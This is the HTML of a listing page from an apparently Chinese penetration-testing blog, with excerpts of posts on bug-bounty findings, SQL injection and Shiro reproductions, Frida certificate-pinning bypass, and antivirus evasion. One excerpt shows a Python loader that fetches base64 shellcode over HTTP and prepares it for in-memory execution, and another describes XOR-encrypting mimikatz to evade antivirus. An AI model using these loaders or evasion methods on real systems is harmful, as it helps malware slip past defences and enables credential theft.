@@ -1,0 +1,230 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>小屁孩的安全博客 - 渗透测试 | 漏洞分析 | 安全研究 | 免杀对抗</title><meta name="author" content="小屁孩"><meta name="copyright" content="小屁孩"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="渗透测试、安全研究、免杀对抗、漏洞分析">
+<meta property="og:type" content="website">
+<meta property="og:title" content="小屁孩的安全博客">
+<meta property="og:url" content="https://www.xiaopihai.online/page/2/index.html">
+<meta property="og:site_name" content="小屁孩的安全博客">
+<meta property="og:description" content="渗透测试、安全研究、免杀对抗、漏洞分析">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://www.xiaopihai.online/img/TX.jpg">
+<meta property="article:author" content="小屁孩">
+<meta property="article:tag" content="Web安全">
+<meta property="article:tag" content="安全研究">
+<meta property="article:tag" content="渗透测试">
+<meta property="article:tag" content="漏洞分析">
+<meta property="article:tag" content="红队">
+<meta property="article:tag" content="网络安全">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://www.xiaopihai.online/img/TX.jpg"><script type="application/ld+json"></script><link rel="shortcut icon" href="/img/favicon.png"><link rel="canonical" href="https://www.xiaopihai.online/page/2/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.5.5"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.2.0/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#1a1a1a')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: '小屁孩的安全博客',
+  isHighlightShrink: false,
+  isToc: false,
+  pageType: 'home'
+}</script><link rel="stylesheet" href="/css/custom.css"><meta name="generator" content="Hexo 8.1.2"></head><body><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/TX.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">17</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">12</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">6</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 思绪的停留点</span></a></div></div></div></div><div class="page" id="body-wrap"><header class="full_page" id="page-header" style="background-image: url(/img/BJ.webp);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">小屁孩的安全博客</span></a></span><div id="menus"><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 思绪的停留点</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="site-info"><h1 id="site-title">小屁孩的安全博客</h1><div id="typed-text"></div><a id="banner-button" href="#content-inner"><i class="fas fa-angles-down"></i> 开始探索</a></div><div id="scroll-down"><i class="fas fa-angle-down scroll-down-effects"></i></div></header><main class="layout" id="content-inner"><div class="recent-posts nc" id="recent-posts"><div class="recent-post-items"><div class="recent-post-item"><div class="post_cover left"><a href="/2026/11/03/08-electric-meter-map/" title="会数数就能画出一座城市的电表地图：未授权地址反查的两个端点"><img class="post-bg" src="/img/WZ12.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="会数数就能画出一座城市的电表地图：未授权地址反查的两个端点"></a></div><div class="recent-post-info"><a class="article-title" href="/2026/11/03/08-electric-meter-map/" title="会数数就能画出一座城市的电表地图：未授权地址反查的两个端点">会数数就能画出一座城市的电表地图：未授权地址反查的两个端点</a><div class="article-meta-wrap"><span class="article-meta"><span class="article-meta-separator">|</span><i class="fas fa-inbox"></i><a class="article-meta__categories" href="/categories/SRC%E5%AE%9E%E6%88%98/">SRC实战</a></span></div><div class="content"> 脱敏声明：两个漏洞均已提交。文中不出现厂商名称、真实域名、真实 NMI&#x2F;MIRN 号段、真实街道地址；厂商代号”某国能源零售商”。所有地址与标识符均为示意值。文中不提供可复现的请求构造。  TL;DR一家能源零售商的报价流程里，有个”手动输入电表号”的兜底功能。它背后的接口不需要任何认证，能把一个电表号（NMI）解析成：  精确街址 + 单元号 + 楼层 是否在供电&#x2F;供气（isNMIOnSupply） 是不是智能电表 客户类别（住宅 &#x2F; 中小企业） 电网分销商  而 NMI 是短、连号、可枚举的数字。 两个端点一叠加，就能批量绘制「电表 → 地址 → 是否在住」的城市级图谱。 这篇文章讲两件事：  一个”前端只需要一个字段，后端却返回整个内部对象”的经典响应过宽问题 当”可枚举的 ID”遇到”未授权的接口”，危害是如何从”信息泄露”变成”全城遍历”的   一、入口：sourcemap 里的一条调用链这个洞是从 sourcemap 挖出来的。 现在的前端工程普遍会在生产环境留 .js.map。很多人以为它只是”源码泄露”（Low&#x2F;Info）...</div></div></div><div class="recent-post-item"><div class="post_cover right"><a href="/2026/10/24/01-reset-code-account-takeover/" title="一个&quot;谁都认&quot;的密码重置码：任意账号接管"><img class="post-bg" src="/img/WZ5.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="一个&quot;谁都认&quot;的密码重置码：任意账号接管"></a></div><div class="recent-post-info"><a class="article-title" href="/2026/10/24/01-reset-code-account-takeover/" title="一个&quot;谁都认&quot;的密码重置码：任意账号接管">一个&quot;谁都认&quot;的密码重置码：任意账号接管</a><div class="article-meta-wrap"><span class="article-meta"><span class="article-meta-separator">|</span><i class="fas fa-inbox"></i><a class="article-meta__categories" href="/categories/SRC%E5%AE%9E%E6%88%98/">SRC实战</a></span></div><div class="content"> 脱敏声明：本文所涉漏洞已由厂商修复，文中不包含任何可执行的请求构造、真实域名、账号与个人信息；厂商名称以”某欧洲团购平台”代称，接口以代号指代。本文目的是记录思路与复盘方法，不构成攻击指引。  TL;DR一个”重置密码”的流程，最后一步同时接受了重置码和邮箱两个参数，但服务端只校验了重置码”存在且未使用”，从来没有校验”这个码是不是发给这个邮箱的”。 结果就是：我用自己的账号申请一次重置，拿到属于自己的合法重置码，然后把邮箱换成任意受害者的邮箱——受害者的密码就被我改了。 这不是”越权读数据”，是直接接管账号。整个链条没有任何需要猜的东西。  一、这是怎么被发现的先交代背景：这是一个欧洲的团购&#x2F;优惠券类电商平台，我在测它的账号体系。团购类业务有个特点——账号里直接挂着可核销的券码和订单，所以账号接管的危害比一般内容站点高一个量级。 我按常规顺序过了一遍账号相关的功能：  注册 → 邮箱验证 登录 → 记住我 &#x2F; 会话保持 改密码（需旧密码，正常） 改邮箱（需旧密码 + 新邮箱确认，正常） 忘记密码 ← 问题在这里  前四个都是”该有的校验都有”，这反而给了我...</div></div></div><div class="recent-post-item"><div class="post_cover left"><a href="/2026/03/18/%E5%B7%A5%E5%85%B7%E9%AD%94%E6%94%B9-mimikatz/" title="工具魔改--mimikatz"><img class="post-bg" src="/img/WZ4.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="工具魔改--mimikatz"></a></div><div class="recent-post-info"><a class="article-title" href="/2026/03/18/%E5%B7%A5%E5%85%B7%E9%AD%94%E6%94%B9-mimikatz/" title="工具魔改--mimikatz">工具魔改--mimikatz</a><div class="article-meta-wrap"><span class="article-meta"><span class="article-meta-separator">|</span><i class="fas fa-inbox"></i><a class="article-meta__categories" href="/categories/%E5%85%8D%E6%9D%80/">免杀</a></span></div><div class="content">免杀思路： 将EXE转为shellcode并保存为bin文件，通过XOR对payload进行加密，再编写自定义Loader在运行时读取、解密并加载执行。 目前存在的问题： 当前主要依赖简单加密（如XOR）和典型加载方式，容易被EDR通过行为特征（如内存执行链）识别。 后续优化方向： 需要从单纯静态规避转向行为对抗，包括优化Loader执行链、增强加密混淆、引入环境检测和执行伪装等。 具体实现： 先将mimikatz的exe文件进行转换为bin文件  加载器：  加载bin文件：  定义加载文件后在主函数里面去调用 123unsigned char* payload;int payload_len;payload=inputFile(&quot;mini.bin&quot;, payload_len);  结果：  加载器没有被杀，shellcode被杀了 进行最简单的xor加密   成功绕过火绒  但是被defder拦截LSASS 访问了，后续可以尝试绕过，360也可以加证书和减熵等方法 </div></div></div><div class="recent-post-item"><div class="post_cover right"><a href="/2026/03/17/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0-shiro550%EF%BC%88cve-2016-4437%EF%BC%89/" title="漏洞复现 shiro550（cve-2016-4437）"><img class="post-bg" src="/img/WZ3.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="漏洞复现 shiro550（cve-2016-4437）"></a></div><div class="recent-post-info"><a class="article-title" href="/2026/03/17/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0-shiro550%EF%BC%88cve-2016-4437%EF%BC%89/" title="漏洞复现 shiro550（cve-2016-4437）">漏洞复现 shiro550（cve-2016-4437）</a><div class="article-meta-wrap"><span class="article-meta"><span class="article-meta-separator">|</span><i class="fas fa-inbox"></i><a class="article-meta__categories" href="/categories/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">漏洞复现</a></span></div><div class="content">shiro框架是apache的一个Java安全框架，提供身份验证、授权、密码和会话管理功能。 1.漏洞原理 当用户登录时勾选 记住我√ 功能，shiro框架会把用户登录信息进行序列化然后进行AES加密再次进行base64编码然后存入到cookie的rememberMe中，因为大多数使用的是AES默认密钥所以导致攻击者可以构造恶意的序列化并且加密后放入rememberme cookie中，服务器在解析cookie时就会进行AES解密最后导致RCE 2.告警研判视角 1.勾选remember选项观察返回包，是否有set-cookie字段值，是否为remember&#x3D;deleteme  2.使用潮汐插件 注：以上仅能判断出为shiro框架 使用工具进行爆破密钥以及利用链  后续也可以进行反弹shell </div></div></div><div class="recent-post-item"><div class="post_cover left"><a href="/2026/02/13/%E5%85%8D%E6%9D%80%E5%AF%B9%E6%8A%97%EF%BC%9Apython%E7%AF%87/" title="免杀对抗：python篇"><img class="post-bg" src="/img/WZ2.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="免杀对抗：python篇"></a></div><div class="recent-post-info"><a class="article-title" href="/2026/02/13/%E5%85%8D%E6%9D%80%E5%AF%B9%E6%8A%97%EF%BC%9Apython%E7%AF%87/" title="免杀对抗：python篇">免杀对抗：python篇</a><div class="article-meta-wrap"><span class="article-meta"><span class="article-meta-separator">|</span><i class="fas fa-inbox"></i><a class="article-meta__categories" href="/categories/%E5%85%8D%E6%9D%80/">免杀</a></span></div><div class="content">加载器 64位 远程加载shellcode 1import ctypes,urllib.request,codecs,base64proxy_handler = urllib.request.ProxyHandler(&#123;&#125;)opener = urllib.request.build_opener(proxy_handler)urllib.request.install_opener(opener)shellcode = urllib.request.urlopen(&#x27;http://127.0.0.1:8080/test.txt&#x27;).read().strip()shellcode = base64.b64decode(shellcode)shellcode =codecs.escape_decode(shellcode)[0]shellcode = bytearray(shellcode)# 设置VirtualAlloc返回类型为ctypes.c_uint64ctypes.windll.kernel32.VirtualAlloc.restyp...</div></div></div><div class="recent-post-item"><div class="post_cover right"><a href="/2025/12/31/php%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1%EF%BC%9Aemlog-sql%E6%B3%A8%E5%85%A51day%E5%A4%8D%E7%8E%B0/" title="PHP代码审计：emlog SQL注入1day复现"><img class="post-bg" src="/img/WZ1.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="PHP代码审计：emlog SQL注入1day复现"></a></div><div class="recent-post-info"><a class="article-title" href="/2025/12/31/php%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1%EF%BC%9Aemlog-sql%E6%B3%A8%E5%85%A51day%E5%A4%8D%E7%8E%B0/" title="PHP代码审计：emlog SQL注入1day复现">PHP代码审计：emlog SQL注入1day复现</a><div class="article-meta-wrap"><span class="article-meta"><span class="article-meta-separator">|</span><i class="fas fa-inbox"></i><a class="article-meta__categories" href="/categories/%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/">代码审计</a></span></div><div class="content">影响版本： emlog 2.1.9 漏洞描述： emlog 2.1.9版本存在sql注入漏洞，漏洞源于&#x2F;admin&#x2F;user.php缺少对外部输入sql语句的验证，导致攻击者可以利用该漏洞执行非法sql命令窃取数据库敏感信息 工具：小皮面板，phpstorm  打开user.php文件通过经验判断看到了input跟踪一下看看  发现根本没有，继续往下看，发现getusers里面有关于sql的查询语句  使用sql监测工具查到这个变量是不可控的  但是发现有一条语句的username有点莫名其妙不知道是哪里传来的  想到这个username应该是我注册管理员的名字，然后进入后台发现确实是这样的  os：那我把payload写到用户名上不就可以了嘛 直接把用单引号闭合然后后面注释掉  但是添加里面没有用户名，而且我不可能注册管理员的时候去加payload呀只能尝试其他的 通过网上搜素发现emlog是可以上传sql备份文件的，我导出后打开备份文件看到了刚刚注册时插入的语句  诶呀！！！这不妥了嘛，在这插入payload不就行了嘛  把sql导入数据中  成了！！！ </div></div></div><div class="recent-post-item"><div class="post_cover left"><a href="/2025/11/24/app%E6%B8%97%E9%80%8F-frida-honk-js%E5%8F%8C%E5%90%91%E9%AA%8C%E8%AF%81%E8%AF%81%E4%B9%A6%E7%BB%95%E8%BF%87/" title="APP渗透-frida-honk-js双向验证证书绕过"><img class="post-bg" src="/img/WZ.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="APP渗透-frida-honk-js双向验证证书绕过"></a></div><div class="recent-post-info"><a class="article-title" href="/2025/11/24/app%E6%B8%97%E9%80%8F-frida-honk-js%E5%8F%8C%E5%90%91%E9%AA%8C%E8%AF%81%E8%AF%81%E4%B9%A6%E7%BB%95%E8%BF%87/" title="APP渗透-frida-honk-js双向验证证书绕过">APP渗透-frida-honk-js双向验证证书绕过</a><div class="article-meta-wrap"><span class="article-meta"><span class="article-meta-separator">|</span><i class="fas fa-inbox"></i><a class="article-meta__categories" href="/categories/%E7%AC%94%E8%AE%B0/">笔记</a></span></div><div class="content">一、前期准备 python环境、frida、frida-tools以及honk-js文件注意：frida不但要pip安装还需要去github里面去下载对应版本 python 3.12.4 frida 3.15.1 需要下载与之对应的github里面版本 安装frida和frida-tools pip install frida   pipinstall frida-tools  frida安装地址：https://github.com/frida/frida/releases/  这里下载的是frida-server-17.5.1-android-x86_64.xz注：如果不知道自己下载x86_64还是x86模拟器可以下载一个终端模拟器把下载好的解压到模拟器的adb.exe的同级目录下 getprop ro.product.cpu.abi honk-js文件 地址：https://github.com/apkunpacker/FridaScripts  在模拟器文件夹搜索adb.exe把js文件放入此同级文件夹中这里将使用SSLUnpinning.js 其他用法看手册 二、实验 ...</div></div></div></div><nav id="pagination"><div class="pagination"><a class="extend prev" rel="prev" href="/"><i class="fas fa-chevron-left fa-fw"></i></a><a class="page-number" href="/">1</a><span class="page-number current">2</span></div></nav></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/TX.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">小屁孩</div><div class="author-info-description">渗透测试、安全研究、免杀对抗、漏洞分析</div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">17</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">12</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">6</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/maoyichen13"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">This is my Blog</div></div><div class="sticky_layout"><div class="card-widget card-categories"><div class="item-headline">
+            <i class="fas fa-folder-open"></i>
+            <span>分类</span>
+            
+          </div>
+          <ul class="card-category-list" id="aside-cat-list">
+            <li class="card-category-list-item "><a class="card-category-list-link" href="/categories/SRC%E5%AE%9E%E6%88%98/"><span class="card-category-list-name">SRC实战</span><span class="card-category-list-count">9</span></a></li><li class="card-category-list-item "><a class="card-category-list-link" href="/categories/%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/"><span class="card-category-list-name">代码审计</span><span class="card-category-list-count">1</span></a></li><li class="card-category-list-item "><a class="card-category-list-link" href="/categories/%E5%85%8D%E6%9D%80/"><span class="card-category-list-name">免杀</span><span class="card-category-list-count">2</span></a></li><li class="card-category-list-item "><a class="card-category-list-link" href="/categories/%E6%96%B9%E6%B3%95%E8%AE%BA/"><span class="card-category-list-name">方法论</span><span class="card-category-list-count">3</span></a></li><li class="card-category-list-item "><a class="card-category-list-link" href="/categories/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/"><span class="card-category-list-name">漏洞复现</span><span class="card-category-list-count">1</span></a></li><li class="card-category-list-item "><a class="card-category-list-link" href="/categories/%E7%AC%94%E8%AE%B0/"><span class="card-category-list-name">笔记</span><span class="card-category-list-count">1</span></a></li>
+          </ul></div><div class="card-widget card-tags"><div class="item-headline"><i class="fas fa-tags"></i><span>标签</span></div><div class="card-tag-cloud"><a href="/tags/%E5%AF%86%E7%A0%81%E4%B8%8EOTP/" style="font-size: 1.1em; color: #999">密码与OTP</a> <a href="/tags/CDN/" style="font-size: 1.1em; color: #999">CDN</a> <a href="/tags/%E7%99%BD%E7%9B%92%E5%AE%A1%E8%AE%A1/" style="font-size: 1.1em; color: #999">白盒审计</a> <a href="/tags/%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/" style="font-size: 1.1em; color: #999">代码审计</a> <a href="/tags/%E5%85%8D%E6%9D%80%E5%AF%B9%E6%8A%97/" style="font-size: 1.1em; color: #999">免杀对抗</a> <a href="/tags/%E8%B4%A6%E5%8F%B7%E6%8E%A5%E7%AE%A1/" style="font-size: 1.23em; color: #999ea6">账号接管</a> <a href="/tags/%E4%B8%9A%E5%8A%A1%E9%80%BB%E8%BE%91/" style="font-size: 1.23em; color: #999ea6">业务逻辑</a> <a href="/tags/%E7%A7%BB%E5%8A%A8%E5%AE%89%E5%85%A8/" style="font-size: 1.23em; color: #999ea6">移动安全</a> <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/" style="font-size: 1.23em; color: #999ea6">漏洞复现</a> <a href="/tags/%E5%B7%A5%E5%85%B7%E4%B8%8E%E6%96%B9%E6%B3%95/" style="font-size: 1.37em; color: #99a4b2">工具与方法</a> <a href="/tags/%E4%BF%A1%E6%81%AF%E6%B3%84%E9%9C%B2/" style="font-size: 1.37em; color: #99a4b2">信息泄露</a> <a href="/tags/%E8%AE%BF%E9%97%AE%E6%8E%A7%E5%88%B6/" style="font-size: 1.5em; color: #99a9bf">访问控制</a></div></div><div class="card-widget card-archives">
+    <div class="item-headline">
+      <i class="fas fa-archive"></i>
+      <span>归档</span>
+      
+    </div>
+  
+    <ul class="card-archive-list">
+      
+        <li class="card-archive-list-item">
+          <a class="card-archive-list-link" href="/archives/2026/12/">
+            <span class="card-archive-list-date">
+              十二月 2026
+            </span>
+            <span class="card-archive-list-count">1</span>
+          </a>
+        </li>
+      
+        <li class="card-archive-list-item">
+          <a class="card-archive-list-link" href="/archives/2026/11/">
+            <span class="card-archive-list-date">
+              十一月 2026
+            </span>
+            <span class="card-archive-list-count">10</span>
+          </a>
+        </li>
+      
+        <li class="card-archive-list-item">
+          <a class="card-archive-list-link" href="/archives/2026/10/">
+            <span class="card-archive-list-date">
+              十月 2026
+            </span>
+            <span class="card-archive-list-count">1</span>
+          </a>
+        </li>
+      
+        <li class="card-archive-list-item">
+          <a class="card-archive-list-link" href="/archives/2026/03/">
+            <span class="card-archive-list-date">
+              三月 2026
+            </span>
+            <span class="card-archive-list-count">2</span>
+          </a>
+        </li>
+      
+        <li class="card-archive-list-item">
+          <a class="card-archive-list-link" href="/archives/2026/02/">
+            <span class="card-archive-list-date">
+              二月 2026
+            </span>
+            <span class="card-archive-list-count">1</span>
+          </a>
+        </li>
+      
+        <li class="card-archive-list-item">
+          <a class="card-archive-list-link" href="/archives/2025/12/">
+            <span class="card-archive-list-date">
+              十二月 2025
+            </span>
+            <span class="card-archive-list-count">1</span>
+          </a>
+        </li>
+      
+        <li class="card-archive-list-item">
+          <a class="card-archive-list-link" href="/archives/2025/11/">
+            <span class="card-archive-list-date">
+              十一月 2025
+            </span>
+            <span class="card-archive-list-count">1</span>
+          </a>
+        </li>
+      
+    </ul>
+  </div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2026 By 小屁孩</span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.5.5"></script><script src="/js/main.js?v=5.5.5"></script><div class="js-pjax"></div><script src="/js/custom.js"></script><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script></div></body></html>
